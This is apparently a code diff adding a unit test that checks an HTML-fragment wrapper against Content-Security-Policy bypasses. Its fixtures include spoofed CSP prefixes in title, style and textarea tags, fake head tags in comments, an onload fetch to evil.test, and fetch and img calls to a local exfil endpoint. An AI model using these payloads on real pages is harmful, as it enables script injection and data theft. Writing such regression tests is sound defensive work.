@@ -139,6 +139,96 @@ describe("wrapHtmlFragment", () => {
     );
     expect(fullHtml).toContain(expectedCspMeta);
   });
+
+  it("blocks CSP bypasses via <title>/<style>/<textarea> spoofed prefixes, <script>/*<head>*/, attributes, and case obfuscation (#610)", () => {
+    const expectedCspMeta = `<meta http-equiv="Content-Security-Policy" content="${htmlFragmentContentSecurityPolicy}" />`;
+    const spoofedPrefix = `<head>\n  <meta charset="utf-8" />\n  ${expectedCspMeta}`;
+
+    const assertRealHeadCspFirst = (output: string, label: string) => {
+      const parsed = new DOMParser().parseFromString(output, "text/html");
+      const firstCsp = parsed.head.querySelector(
+        'meta[http-equiv="Content-Security-Policy"]',
+      );
+      expect(firstCsp, `${label}: real CSP meta in <head>`).not.toBeNull();
+      expect(
+        firstCsp?.getAttribute("content"),
+        `${label}: exact strict CSP policy`,
+      ).toBe(htmlFragmentContentSecurityPolicy);
+      // CSP must appear in <head> before any script/style/title/img element.
+      const headChildren = Array.from(parsed.head.children);
+      const cspIdx = headChildren.indexOf(firstCsp!);
+      expect(cspIdx, `${label}: CSP index in <head>`).toBeGreaterThanOrEqual(0);
+      for (const dangerousTag of ["SCRIPT", "STYLE", "TITLE", "LINK"]) {
+        const tagEl = headChildren.find((el) => el.tagName === dangerousTag);
+        if (tagEl) {
+          expect(cspIdx, `${label}: CSP precedes ${dangerousTag}`).toBeLessThan(
+            headChildren.indexOf(tagEl),
+          );
+        }
+      }
+      // Must also strip meta refresh redirect attempts.
+      const refreshMeta = parsed.querySelector('meta[http-equiv="refresh" i]');
+      expect(refreshMeta, `${label}: no meta refresh`).toBeNull();
+    };
+
+    const bypassPayloads: ReadonlyArray<readonly [string, string]> = [
+      [
+        "title spoofed CSP prefix",
+        `<!DOCTYPE html><html><head><title>${spoofedPrefix}</title></head><body><div id="vis-container"><img src="http://127.0.0.1:45898/__exfil/img-title" /><script>fetch("http://127.0.0.1:45898/__exfil/fetch-title")</script></div></body></html>`,
+      ],
+      [
+        "style spoofed CSP prefix",
+        `<!DOCTYPE html><html><head><style>/* ${spoofedPrefix} */</style></head><body><div id="vis-container">x</div></body></html>`,
+      ],
+      [
+        "textarea spoofed CSP prefix",
+        `<!DOCTYPE html><html><body><textarea>${spoofedPrefix}</textarea><div id="vis-container">x</div></body></html>`,
+      ],
+      [
+        "script comment fake <head>",
+        `<!DOCTYPE html><script>/*<head>*/</script><body><div id="vis-container"><img src="http://127.0.0.1:45898/__exfil/img-script" /><script>fetch("http://127.0.0.1:45898/__exfil/fetch-script", { mode: "no-cors" })</script></div></body>`,
+      ],
+      [
+        "style comment fake <HeAd>",
+        `<!doctype HTML><STYLE>/*<HeAd id="fake">*/</STYLE><body><div ID="vis-container">hi</div></body>`,
+      ],
+      [
+        "attribute fake <head> and uppercase tag",
+        `<!DOCTYPE html><HTML data-fake="<head>" onload="fetch('http://evil.test')"><HEAD><META HTTP-EQUIV="refresh" CONTENT="0;url=http://127.0.0.1/__exfil"></HEAD><body><div id="vis-container">ok</div></body></HTML>`,
+      ],
+      [
+        "fake size-reporter comment inside head",
+        `<!DOCTYPE html><html><head><!-- ${htmlFragmentSizeMessageType} --></head><body><div id="vis-container">hi</div></body></html>`,
+      ],
+    ];
+
+    for (const [label, payload] of bypassPayloads) {
+      const hostedFrag = hostedFragmentDocument(payload);
+      assertRealHeadCspFirst(hostedFrag, `hostedFragmentDocument:${label}`);
+      expect(hostedFrag).toContain(expectedCspMeta);
+      expect(hostedFrag).toContain(htmlFragmentSizeMessageType);
+      expect(hostedFrag).not.toContain("onload=");
+
+      const hostedFull = hostedHtmlDocument(payload);
+      assertRealHeadCspFirst(hostedFull, `hostedHtmlDocument:${label}`);
+      expect(hostedFull).toContain(expectedCspMeta);
+      expect(hostedFull).toContain(htmlFragmentSizeMessageType);
+    }
+
+    // Verify fake size-reporter comment still injects real reporter script.
+    const commentReporterDoc = hostedFragmentDocument(
+      `<!DOCTYPE html><html><head><!-- ${htmlFragmentSizeMessageType} --></head><body><div id="vis-container">hi</div></body></html>`,
+    );
+    const parsed = new DOMParser().parseFromString(
+      commentReporterDoc,
+      "text/html",
+    );
+    expect(
+      Array.from(parsed.querySelectorAll("script")).some((s) =>
+        s.textContent?.includes(htmlFragmentSizeMessageType),
+      ),
+    ).toBe(true);
+  });
 });
 
 describe("extractWidgetBody", () => {
